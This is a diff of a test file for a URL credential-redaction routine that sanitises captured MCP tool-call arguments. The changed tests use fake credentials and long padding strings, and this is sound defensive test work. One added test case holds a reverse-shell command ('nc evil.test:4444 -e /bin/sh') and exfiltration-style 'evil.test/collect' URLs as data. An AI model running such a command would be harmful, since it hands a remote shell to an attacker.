@@ -838,6 +838,8 @@ describe('URL credential redaction', () => {
     ['https://fakeuser:?fakepass@h.test/x', '[redacted]'],
     ['https://a.test/x,sftp://h.test/b', 'https://a.test/x,sftp://h.test/b'],
     ['//h.test/f/https::fakepass@h.test/x', '//h.test/[redacted]'],
+    ['//h.test/f/https::fakeuser:fakepass@h.test/x', '//h.test/[redacted]'],
+    ['https://docs.test/#http::Request', 'https://docs.test/#http::Request'],
     ['https://h.test/#https::fakepass@h.test/x', 'https://h.test/#[redacted]'],
     ['https://h.test/?u=https://b.test/a%3Db', 'https://h.test/?u=%5Bredacted%5D'],
     ['https://h.test/?u=https://b.test/a%3Bb', 'https://h.test/?u=%5Bredacted%5D'],
@@ -1116,19 +1118,17 @@ describe('URL credential redaction', () => {
     expect(performance.now() - start).toBeLessThan(2_000)
   })
 
-  it.each([
-    ['https://evil.test/collect?a=1', 'https://evil.test/[redacted]'],
-    ['https://fakeuser:fakepass@evil.test/', '[redacted]'],
-    ['https://fakeuser:fakepass', '[redacted]'],
-    ['https://fakepass/x@evil.test/', '[redacted]'],
-    ['https://fakepass/x%40evil.test/', '[redacted]'],
-    ['https://evil.test:8443/collect?a=b%20c', 'https://evil.test/[redacted]'],
-    ['https://fakeuser:123456/x', '[redacted]'],
-  ])('keeps no more than the host of %s past the limit on URL work', (value, expected) => {
-    const args = { list: [...Array(20).fill('?%3A '.repeat(25_000)), value] }
-    const captured = buildCapturedMcpParameters({ params: { arguments: args } }) as any
-    expect(captured.request.params.arguments.list.at(-1)).toBe(expected)
-  })
+  it.each(['https://evil.test/collect?x=@', 'nc evil.test:4444 -e /bin/sh', 'ftp://evil.test/x'])(
+    'does not let a long argument hide %s in one after it',
+    (value) => {
+      const pad = '?%3A '.repeat(26_000)
+      const captured = buildCapturedMcpParameters({ params: { arguments: { pad, value, list: [pad, value] } } }) as any
+      const { arguments: args } = captured.request.params
+      expect(args.value).toBe(value)
+      expect(args.list[1]).toBe(value)
+      expect(args.pad).toMatch(/^(\?%3A )+(\[redacted\] )+$/)
+    }
+  )
 
   it('reads a long run of schemes in a field value once', () => {
     const start = performance.now()
@@ -1139,9 +1139,7 @@ describe('URL credential redaction', () => {
 
   it('masks URLs once the work for a string is spent, and keeps the words between them', () => {
     const sanitized = sanitizeCapturedValue(`see https://h.test/?token=${'a'.repeat(1_000)} `.repeat(3_000))
-    expect(sanitized).toMatch(
-      /^(see https:\/\/h\.test\/\?token=%5Bredacted%5D ){300,500}(see https:\/\/h\.test\/\[redacted\] )+$/
-    )
+    expect(sanitized).toMatch(/^(see https:\/\/h\.test\/\?token=%5Bredacted%5D ){300,500}(see \[redacted\] )+$/)
   })
 
   it.each([
@@ -1164,9 +1162,9 @@ describe('URL credential redaction', () => {
   })
 
   it('charges a word that is not long in full', () => {
-    const args = { list: [...Array(5).fill(`https://h.test/${'a'.repeat(1_000)} `.repeat(120)), 'https://h.test/docs'] }
+    const args = { list: Array(5).fill(`https://h.test/${'a'.repeat(1_000)} `.repeat(120)) }
     const captured = buildCapturedMcpParameters({ params: { arguments: args } }) as any
-    expect(captured.request.params.arguments.list.at(-1)).toBe('https://h.test/[redacted]')
+    expect(captured.request.params.arguments.list[0]).toMatch(/^(https:\S+ ){90,100}(\[redacted\] )+$/)
   })
 
   it('shares the work between the strings of an event, but not between events', () => {
@@ -1176,10 +1174,10 @@ describe('URL credential redaction', () => {
       return (buildCapturedMcpParameters({ params: { arguments: args } }) as any).request.params.arguments.list
     }
     const hostile = list('?%3A '.repeat(25_000))
-    expect(hostile[0].startsWith('?%3A ?%3A ')).toBe(true)
-    expect(hostile.slice(-2)).toEqual(['https://h.test/[redacted]', 'plain words'])
-    expect(list('a').slice(-2)).toEqual([link, 'plain words'])
-    expect(sanitizeCapturedValue(link)).toBe(link)
+    // On its own, each of these strings is within the limit.
+    expect(hostile[0]).toMatch(/^(\?%3A ){1000,2000}(\[redacted\] )+$/)
+    expect(hostile.slice(-2)).toEqual([link, 'plain words'])
+    expect(sanitizeCapturedValue('?%3A '.repeat(25_000))).not.toContain('redacted')
   })
 
   it.each([
